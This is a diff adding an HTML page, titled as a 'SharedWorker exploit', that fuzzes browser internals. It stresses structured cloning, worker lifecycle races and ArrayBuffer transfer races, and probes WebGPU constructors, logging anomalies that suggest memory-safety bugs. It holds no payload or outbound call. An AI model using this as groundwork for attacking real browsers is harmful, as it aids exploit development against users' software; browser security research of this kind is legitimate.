@@ -1,0 +1,284 @@
+<!DOCTYPE html>
+<html><head><title>v99 SharedWorker exploit</title>
+<style>body{background:#000;color:#0f0;font:11px monospace;white-space:pre-wrap;word-break:break-all}</style>
+</head><body>
+<div id="out"></div>
+<script>
+var o = document.getElementById('out');
+var l = '';
+function p(s) { l += s + '\n'; o.textContent = l; }
+p('BUILD:v99 SharedWorker exploitation');
+
+// ============================================
+// T1: Structured clone edge cases
+// ============================================
+p('');
+p('=== T1: Structured clone attacks ===');
+(function() {
+  var workerCode = [
+    'var ports = [];',
+    'onconnect = function(e) {',
+    '  var port = e.ports[0];',
+    '  ports.push(port);',
+    '  port.onmessage = function(m) {',
+    '    var d = m.data;',
+    '    if (d.type === "echo") { port.postMessage({type:"echo", data: d.data}); }',
+    '    if (d.type === "transfer") {',
+    '      try {',
+    '        var ab = d.buffer;',
+    '        var view = new Uint8Array(ab);',
+    '        view[0] = 0xDE; view[1] = 0xAD;',
+    '        port.postMessage({type:"transferred", len: ab.byteLength, first: view[0]}, [ab]);',
+    '      } catch(e) { port.postMessage({type:"err", msg: e.message}); }',
+    '    }',
+    '    if (d.type === "flood") {',
+    '      for (var i = 0; i < ports.length; i++) {',
+    '        for (var j = 0; j < 100; j++) {',
+    '          ports[i].postMessage({type:"flood", i:j, from:ports.indexOf(port)});',
+    '        }',
+    '      }',
+    '    }',
+    '    if (d.type === "bigclone") {',
+    '      try {',
+    '        var arr = [];',
+    '        for (var i = 0; i < 1000; i++) arr.push({idx:i, nested:{a:new Float64Array(10)}});',
+    '        port.postMessage({type:"bigclone", len: arr.length});',
+    '      } catch(e) { port.postMessage({type:"err", msg: e.message}); }',
+    '    }',
+    '    if (d.type === "multiTransfer") {',
+    '      try {',
+    '        var bufs = [];',
+    '        for (var i = 0; i < 50; i++) bufs.push(new ArrayBuffer(1024));',
+    '        port.postMessage({type:"multiTransfer", count: bufs.length}, bufs);',
+    '      } catch(e) { port.postMessage({type:"err", msg: e.message}); }',
+    '    }',
+    '    if (d.type === "selfRef") {',
+    '      try {',
+    '        var obj = {a: 1};',
+    '        obj.self = obj;',
+    '        port.postMessage({type:"selfRef", obj: obj});',
+    '      } catch(e) { port.postMessage({type:"err", msg: "selfRef:" + e.message}); }',
+    '    }',
+    '  };',
+    '  port.start();',
+    '  port.postMessage({type:"connected", portCount: ports.length});',
+    '};'
+  ].join('\n');
+
+  var blob = new Blob([workerCode], {type: 'application/javascript'});
+  var url = URL.createObjectURL(blob);
+  var msgCount = 0;
+
+  // Connect 5 ports simultaneously
+  var workers = [];
+  for (var i = 0; i < 5; i++) {
+    (function(idx) {
+      var sw = new SharedWorker(url);
+      sw.port.onmessage = function(e) {
+        msgCount++;
+        var d = e.data;
+        if (d.type === 'connected') {
+          p('T1: port' + idx + ' connected (total=' + d.portCount + ')');
+        } else if (d.type === 'err') {
+          p('T1: port' + idx + ' ERR: ' + d.msg.substring(0,80));
+        } else if (d.type !== 'flood') {
+          p('T1: port' + idx + ' got ' + d.type);
+        }
+      };
+      sw.port.start();
+      workers.push(sw);
+    })(i);
+  }
+
+  setTimeout(function() {
+    p('T1: 5 ports connected, sending tests...');
+
+    // Test 1a: Transfer ArrayBuffer from main to worker
+    var ab = new ArrayBuffer(4096);
+    new Uint8Array(ab).fill(0x41);
+    workers[0].port.postMessage({type:'transfer', buffer: ab}, [ab]);
+    p('T1a: AB transferred, neutered=' + (ab.byteLength === 0));
+
+    // Test 1b: Try to send the SAME neutered buffer again
+    try {
+      workers[1].port.postMessage({type:'transfer', buffer: ab}, [ab]);
+      p('T1b: double transfer SUCCEEDED (BAD!)');
+    } catch(e) { p('T1b: double transfer blocked: ' + e.message.substring(0,60)); }
+
+    // Test 1c: Send self-referential object
+    workers[2].port.postMessage({type:'selfRef'});
+
+    // Test 1d: Flood from worker to all ports
+    workers[0].port.postMessage({type:'flood'});
+
+    // Test 1e: Big clone with typed arrays
+    workers[3].port.postMessage({type:'bigclone'});
+
+    // Test 1f: Multiple buffer transfer from worker
+    workers[4].port.postMessage({type:'multiTransfer'});
+
+  }, 500);
+
+  setTimeout(function() {
+    p('T1: total messages received: ' + msgCount);
+  }, 2000);
+})();
+
+// ============================================
+// T2: Worker creation/destruction race
+// ============================================
+p('');
+p('=== T2: Worker lifecycle race ===');
+(function() {
+  var raceCode = [
+    'var state = {counter: 0, ports: []};',
+    'onconnect = function(e) {',
+    '  var port = e.ports[0];',
+    '  state.ports.push(port);',
+    '  state.counter++;',
+    '  port.onmessage = function(m) {',
+    '    if (m.data === "state") port.postMessage({counter: state.counter, ports: state.ports.length});',
+    '    if (m.data === "alloc") {',
+    '      var arrs = [];',
+    '      for (var i = 0; i < 100; i++) arrs.push(new ArrayBuffer(10000));',
+    '      port.postMessage({alloc: arrs.length});',
+    '      arrs = null;',
+    '    }',
+    '  };',
+    '  port.start();',
+    '};'
+  ].join('\n');
+
+  var blob = new Blob([raceCode], {type:'application/javascript'});
+  var url = URL.createObjectURL(blob);
+
+  // Rapidly create and query workers
+  var created = 0;
+  var responses = 0;
+
+  function spawnAndQuery() {
+    if (created >= 20) return;
+    var sw = new SharedWorker(url);
+    sw.port.onmessage = function(e) {
+      responses++;
+      if (e.data.counter) p('T2: spawn' + created + ' counter=' + e.data.counter + ' ports=' + e.data.ports);
+      if (e.data.alloc) p('T2: spawn' + created + ' alloc=' + e.data.alloc);
+    };
+    sw.port.start();
+    sw.port.postMessage('state');
+    if (created % 5 === 0) sw.port.postMessage('alloc');
+    created++;
+    setTimeout(spawnAndQuery, 10);
+  }
+  spawnAndQuery();
+
+  setTimeout(function() { p('T2: created=' + created + ' responses=' + responses); }, 2000);
+})();
+
+// ============================================
+// T3: Transfer race - send same AB to worker + use locally
+// ============================================
+p('');
+p('=== T3: Transfer race ===');
+(function() {
+  var raceWorkerCode = [
+    'onconnect = function(e) {',
+    '  var port = e.ports[0];',
+    '  port.onmessage = function(m) {',
+    '    if (m.data.buf) {',
+    '      var view = new Uint8Array(m.data.buf);',
+    '      var sum = 0;',
+    '      for (var i = 0; i < view.length; i++) sum += view[i];',
+    '      port.postMessage({sum: sum, len: m.data.buf.byteLength});',
+    '    }',
+    '  };',
+    '  port.start();',
+    '};'
+  ].join('\n');
+
+  var blob = new Blob([raceWorkerCode], {type:'application/javascript'});
+  var url = URL.createObjectURL(blob);
+
+  // Create buffer and try to race: transfer + local access
+  for (var attempt = 0; attempt < 10; attempt++) {
+    (function(att) {
+      var ab = new ArrayBuffer(65536);
+      var view = new Uint8Array(ab);
+      view.fill(att);
+
+      var sw = new SharedWorker(url);
+      sw.port.onmessage = function(e) {
+        p('T3: att' + att + ' worker got sum=' + e.data.sum + ' len=' + e.data.len);
+      };
+      sw.port.start();
+
+      // Transfer the buffer
+      try {
+        sw.port.postMessage({buf: ab}, [ab]);
+      } catch(e) {}
+
+      // Immediately try to read the buffer (should be neutered)
+      try {
+        var localView = new Uint8Array(ab);
+        if (localView.length > 0) {
+          p('T3: att' + att + ' LOCAL READ AFTER TRANSFER! len=' + localView.length + ' val=' + localView[0]);
+        }
+      } catch(e) {}
+
+      // Try to create a new view on the transferred buffer
+      try {
+        var dv = new DataView(ab);
+        if (ab.byteLength > 0) {
+          p('T3: att' + att + ' DataView on transferred AB! len=' + ab.byteLength);
+        }
+      } catch(e) {}
+    })(attempt);
+  }
+})();
+
+// ============================================
+// T4: WebGPU constructor probing
+// ============================================
+p('');
+p('=== T4: WebGPU constructors ===');
+(function() {
+  var gpuClasses = ['GPUBuffer','GPUQueue','GPUCommandEncoder','GPUBufferUsage',
+    'GPUColorWrite','GPUComputePassEncoder','GPUMapMode','GPURenderPassEncoder',
+    'GPUShaderStage','GPUTextureUsage'];
+
+  for (var i = 0; i < gpuClasses.length; i++) {
+    var name = gpuClasses[i];
+    if (typeof window[name] === 'undefined') continue;
+    var cls = window[name];
+
+    // Try direct construction
+    try {
+      var inst = new cls();
+      p('T4: new ' + name + '() = ' + typeof inst);
+    } catch(e) { p('T4: new ' + name + '(): ' + e.message.substring(0,50)); }
+
+    // Probe prototype methods
+    try {
+      var proto = cls.prototype;
+      var methods = Object.getOwnPropertyNames(proto);
+      if (methods.length > 2) {
+        p('T4: ' + name + '.proto: ' + methods.join(','));
+      }
+    } catch(e) {}
+
+    // Check for static properties (usage flags)
+    try {
+      var statics = Object.getOwnPropertyNames(cls);
+      var vals = [];
+      for (var j = 0; j < statics.length; j++) {
+        if (statics[j] !== 'prototype' && statics[j] !== 'name' && statics[j] !== 'length') {
+          vals.push(statics[j] + '=' + cls[statics[j]]);
+        }
+      }
+      if (vals.length > 0) p('T4: ' + name + ' statics: ' + vals.join(','));
+    } catch(e) {}
+  }
+})();
+
+setTimeout(function() { p(''); p('=== ALL DONE ==='); }, 5000);
+</script></body></html>
